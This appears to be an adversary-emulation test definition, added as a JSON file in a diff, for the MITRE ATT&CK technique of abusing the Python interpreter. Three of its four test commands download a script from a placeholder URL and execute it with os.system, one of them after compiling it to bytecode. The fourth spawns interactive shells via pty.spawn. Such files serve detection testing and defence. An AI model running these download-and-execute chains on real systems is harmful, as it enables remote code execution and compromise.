@@ -1,0 +1,31 @@
+{
+  "ID": "T1059.006",
+  "Title": "Command and Scripting Interpreter: Python",
+  "Description": "Adversaries abuse Python's interpreter to download and execute payloads, build malicious scripts and compiled bytecode, or spawn interactive shells, enabling code execution that blends in with legitimate scripting activity.",
+  "atomic_tests": [
+    {
+      "title": "Execute shell script via python's command mode arguement",
+      "auto_generated_guid": "3a95cdb2-c6ea-4761-b24e-02b71889b8bb",
+      "description": "Uses Python's -c command mode to download a shell script via requests, write it to disk, and execute it locally.",
+      "command": "which_python=$(which python || which python3 || which python3.9 || which python2)\n$which_python -c 'import requests;import os;url = \"#{script_url}\";malicious_command = \"#{executor} #{payload_file_name} #{script_args}\";session = requests.session();source = session.get(url).content;fd = open(\"#{payload_file_name}\", \"wb+\");fd.write(source);fd.close();os.system(malicious_command)'\n"
+    },
+    {
+      "title": "Execute Python via scripts",
+      "auto_generated_guid": "6c4d1dcb-33c7-4c36-a8df-c6cfd0408be8",
+      "description": "Builds a Python script via shell echo commands that downloads and executes a shell script, then runs the script with Python.",
+      "command": "which_python=$(which python || which python3 || which python3.9 || which python2)\necho 'import requests' > #{python_script_name}\necho 'import os' >> #{python_script_name}\necho 'url = \"#{script_url}\"' >> #{python_script_name}\necho 'malicious_command = \"#{executor} #{payload_file_name} #{script_args}\"' >> #{python_script_name}\necho 'session = requests.session()' >> #{python_script_name}\necho 'source = session.get(url).content' >> #{python_script_name}\necho 'fd = open(\"#{payload_file_name}\", \"wb+\")' >> #{python_script_name}\necho 'fd.write(source)' >> #{python_script_name}\necho 'fd.close()' >> #{python_script_name}\necho 'os.system(malicious_command)' >> #{python_script_name}\n$which_python #{python_script_name}\n"
+    },
+    {
+      "title": "Execute Python via Python executables",
+      "auto_generated_guid": "0b44d79b-570a-4b27-a31f-3bf2156e5eaa",
+      "description": "Creates a Python script, compiles it to a .pyc binary, and executes the compiled binary which downloads and runs an external malicious payload.",
+      "command": "which_python=$(which python || which python3 || which python3.9 || which python2)\necho 'import requests' > #{python_script_name}\necho 'import os' >> #{python_script_name}\necho 'url = \"#{script_url}\"' >> #{python_script_name}\necho 'malicious_command = \"#{executor} #{payload_file_name} #{script_args}\"' >> #{python_script_name}\necho 'session = requests.session()' >> #{python_script_name}\necho 'source = session.get(url).content' >> #{python_script_name}\necho 'fd = open(\"#{payload_file_name}\", \"wb+\")' >> #{python_script_name}\necho 'fd.write(source)' >> #{python_script_name}\necho 'fd.close()' >> #{python_script_name}\necho 'os.system(malicious_command)' >> #{python_script_name}\n$which_python -c 'import py_compile; py_compile.compile(\"#{python_script_name}\", \"#{python_binary_name}\")'\n$which_python #{python_binary_name}\n"
+    },
+    {
+      "title": "Python pty module and spawn function used to spawn sh or bash",
+      "auto_generated_guid": "161d694c-b543-4434-85c3-c3a433e33792",
+      "description": "Uses Python's pty.spawn function to spawn an interactive sh shell followed by a bash shell.",
+      "command": "which_python=$(which python || which python3 || which python3.9 || which python2)\n$which_python -c \"import pty;pty.spawn('/bin/sh')\"\nexit\n$which_python -c \"import pty;pty.spawn('/bin/bash')\"\nexit"
+    }
+  ]
+}
